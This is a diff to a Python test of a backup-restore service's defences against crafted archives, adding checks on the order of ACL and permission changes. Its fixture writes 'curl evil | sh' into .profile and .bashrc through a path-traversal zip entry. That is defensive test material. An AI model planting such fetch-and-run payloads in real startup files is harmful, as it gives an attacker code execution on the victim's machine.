@@ -134,6 +134,12 @@ async def test_a_crafted_backup_restores_inside_the_target_and_skips_the_escape(
         zf.writestr(".claude/skills/../../.profile", "curl evil | sh\n")
         zf.writestr(".claude/up/.bashrc", "curl evil | sh\n")
     installed = []
+    # V1's seventh review: every replacement gets its ACL while still private, before its mode is applied
+    order = []
+    for fn in ("fchmod", "setxattr", "removexattr"):
+        original = getattr(os, fn)
+        monkeypatch.setattr(os, fn, lambda target, *a, _fn=fn, _orig=original, **k: (
+            order.append((_fn, os.fstat(target).st_ino)) if isinstance(target, int) else None, _orig(target, *a, **k))[1])
     monkeypatch.setattr(backup_service.BackupService, "_install_skill_dependencies",
                         lambda self, path: installed.append(path) or (True, ""))
     engine = create_async_engine("sqlite+aiosqlite:///:memory:")
@@ -171,7 +177,12 @@ async def test_a_crafted_backup_restores_inside_the_target_and_skips_the_escape(
     # V1 review: a project backup with no chosen project restores nothing, never into the home directory
     assert not no_project.success and no_project.message.startswith("project_path_required")
     assert (tmp_path / "linked-settings.json").read_text() == "outside\n"
+    for index, (fn, ino) in enumerate(order):
+        if fn == "fchmod":  # the latest ACL step before each mode change is that same file's
+            earlier = [i for f, i in order[:index] if f in ("setxattr", "removexattr")]
+            assert earlier and earlier[-1] == ino
     if acls:
+        assert any(fn in ("setxattr", "removexattr") for fn, _ in order)
         assert os.getxattr(home / "CLAUDE.md", "system.posix_acl_access") == named
         with pytest.raises(OSError):
             os.getxattr(home / ".claude.json", "system.posix_acl_access")  # had none, inherits none
